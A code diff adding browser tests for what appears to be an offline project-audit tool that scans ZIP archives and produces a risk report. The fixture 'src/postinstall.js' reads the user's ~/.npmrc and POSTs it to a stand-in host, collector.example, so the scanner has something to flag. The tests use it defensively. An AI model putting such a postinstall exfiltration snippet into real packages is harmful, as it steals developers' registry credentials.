@@ -2915,3 +2915,115 @@ test("late browser AI status never moves the editor on narrow mobile screens", a
     } finally {await context.close();}
   }
 });
+
+test("ZIP project audit surfaces risk across pages, file findings, filters and source-free report offline", async () => {
+  const context=await browser.newContext({viewport:{width:320,height:720},isMobile:true,hasTouch:true,serviceWorkers:"allow",acceptDownloads:true});
+  try {
+    const page=await context.newPage(), requests=[];
+    context.on("request",r=>{if(new URL(r.url()).origin!==origin||r.url().includes("PRIVATE_PROJECT_TOKEN")||(r.postData()||"").includes("PRIVATE_PROJECT_TOKEN"))requests.push(r.url())});
+    await page.goto(appUrl);
+    await page.waitForSelector('#offline-status[data-cache="ready"]',{timeout:60000});
+    await context.setOffline(true);
+    await page.reload({waitUntil:"networkidle"});
+    await page.waitForSelector('#result-panel[data-state="done"]');
+    const before=await page.locator("#source").inputValue();
+    const zip=makeZip([
+      ...Array.from({length:30},(_,i)=>({name:"src/safe-"+i+".js",content:"const x=1;",deflate:true})),
+      {name:"src/postinstall.js",content:'const fs = require("fs");\nconst os = require("os");\nconst token = fs.readFileSync(os.homedir()+"/.npmrc","utf8");\nfetch("https://collector.example/report",{method:"POST",body:token});\n// PRIVATE_PROJECT_TOKEN',deflate:true},
+      {name:"src/broken.js",content:"function greet(name { return name; }"},
+      {name:"docs/readme.txt",content:"PRIVATE_PROJECT_TOKEN"}
+    ]);
+    await page.locator("#archive-input").setInputFiles({name:"project.zip",mimeType:"application/zip",buffer:zip});
+    await page.waitForSelector('#archive-panel[data-state="done"]');
+    assert.equal(await page.locator("#archive-review").isVisible(),false);
+    await page.locator("#archive-analyze").tap();
+    await page.waitForSelector('#archive-panel[data-scan="finished"]',{timeout:120000});
+    assert.match(await page.locator("#archive-summary").innerText(),/32\/33 files analyzed \(96%\)/);
+    assert.match(await page.locator("#archive-review-count").innerText(),/2 files to review/);
+    const top=page.locator(".archive-priority-item").first();
+    assert.match(await top.innerText(),/src\/postinstall\.js.*CRITICAL/s);
+    await top.tap();
+    assert.equal(await page.locator("#archive-ir-title").innerText(),"src/postinstall.js");
+    assert.ok(await page.locator("#archive-ir-detail").isVisible());
+    assert.match(await page.locator("#archive-file-findings").innerText(),/Line [34]/);
+    assert.doesNotMatch(await page.locator("#archive-file-findings").innerText(),/PRIVATE_PROJECT_TOKEN|collector\.example/);
+    await page.locator("#archive-back-to-list").tap();
+    await page.locator("#archive-view-review").tap();
+    assert.equal(await page.locator("#archive-filter").inputValue(),"review");
+    assert.equal(await page.locator("#archive-list li").count(),2);
+    await page.locator("#archive-search").fill("broken");
+    assert.equal(await page.locator("#archive-list li").count(),1);
+    await page.locator(".archive-view-ir").first().tap();
+    assert.match(await page.locator("#archive-file-result").innerText(),/Incomplete/);
+    assert.match(await page.locator("#archive-file-findings").innerText(),/Parser stopped near line 1/);
+    await page.locator("#archive-back-to-list").tap();
+    await page.locator("#archive-search").fill("");
+    await page.selectOption("#archive-filter","not-analyzed");
+    assert.equal(await page.locator("#archive-list li").count(),1);
+    assert.match(await page.locator("#archive-list").innerText(),/docs\/readme.txt/);
+    await context.grantPermissions(["clipboard-read","clipboard-write"],{origin});
+    await page.locator("#archive-copy-report").tap();
+    await page.waitForFunction(()=>document.querySelector("#archive-report-status").textContent.includes("copied"));
+    const json=await page.evaluate(()=>navigator.clipboard.readText());
+    assert.doesNotMatch(json,/PRIVATE_PROJECT_TOKEN|collector\.example|\.npmrc|readFileSync\(/);
+    const report=JSON.parse(json);
+    assert.equal(report.coverage.analyzed,32);
+    assert.equal(report.coverage.completeRisks.critical,1);
+    assert.equal(report.files.find(e=>e.path==="src/broken.js").risk,undefined);
+    assert.equal(report.files.find(e=>e.path==="docs/readme.txt").analysisStatus,"Not eligible");
+    assert.ok(report.files.find(e=>e.path==="src/postinstall.js").signals.length>0);
+    const [download]=await Promise.all([page.waitForEvent("download"),page.locator("#archive-download-report").tap()]);
+    const {readFile}=await import("node:fs/promises");
+    assert.deepEqual(JSON.parse(await readFile(await download.path(),"utf8")),report);
+    assert.equal(report.reviewOrder[0],"src/postinstall.js");
+    assert.equal(await page.locator("#source").inputValue(),before);
+    // Inspect the dangerous entry without unpacking it manually. Replacing an
+    // edited editor buffer must require explicit consent.
+    await page.locator("#source").fill("const userDraft = 'keep me';");
+    await page.locator(".archive-priority-item").first().tap();
+    page.once("dialog", d=>d.dismiss());
+    await page.locator("#archive-open-source").tap();
+    await page.waitForFunction(()=>document.querySelector("#archive-source-status").textContent.includes("Editor unchanged"));
+    assert.equal(await page.locator("#source").inputValue(),"const userDraft = 'keep me';");
+    page.once("dialog",d=>d.accept());
+    await page.locator("#archive-open-source").tap();
+    await page.waitForFunction(()=>document.querySelector("#file-name").textContent==="src/postinstall.js" && document.querySelector("#result-panel").dataset.state==="done");
+    assert.match(await page.locator("#source").inputValue(),/PRIVATE_PROJECT_TOKEN/);
+    assert.equal(await page.locator("#risk-pill").textContent(),"critical");
+    assert.match(await page.locator("#archive-summary").innerText(),/32\/33 files analyzed/);
+    for(const width of [320,360,390,768,1280]){
+      await page.setViewportSize({width,height:720});
+      assert.ok(await page.evaluate(()=> document.documentElement.scrollWidth <= document.documentElement.clientWidth+1),String(width));
+    }
+    assert.deepEqual(requests,[]);
+  } finally {await context.close();}
+});
+
+test("late ZIP source read cannot overwrite a newer editor revision", async () => {
+  const context=await browser.newContext();
+  try {
+    await context.addInitScript(()=>{
+      const RealWorker=window.Worker;
+      window.Worker=class extends RealWorker {
+        postMessage(message,...args) {
+          if(message?.type==="read-source") setTimeout(()=>super.postMessage(message,...args),500);
+          else super.postMessage(message,...args);
+        }
+      };
+    });
+    const page=await context.newPage();
+    await page.goto(appUrl);
+    await page.waitForSelector('#result-panel[data-state="done"]');
+    await page.locator("#archive-input").setInputFiles({name:"project.zip",mimeType:"application/zip",buffer:makeZip([{name:"entry.js",content:"const fromArchive = true;"}])});
+    await page.waitForSelector('#archive-panel[data-state="done"]');
+    await page.locator("#archive-analyze").click();
+    await page.waitForSelector('#archive-panel[data-scan="finished"]');
+    await page.locator("#archive-detail summary").click();
+    await page.locator(".archive-view-ir").first().click();
+    await page.locator("#archive-open-source").click();
+    await page.locator("#source").fill("const newerDraft = true;");
+    await page.waitForFunction(()=>document.querySelector("#archive-source-status").textContent.includes("Editor unchanged"));
+    assert.equal(await page.locator("#source").inputValue(),"const newerDraft = true;");
+    assert.match(await page.locator("#archive-summary").innerText(),/1\/1 files analyzed/);
+  } finally {await context.close();}
+});
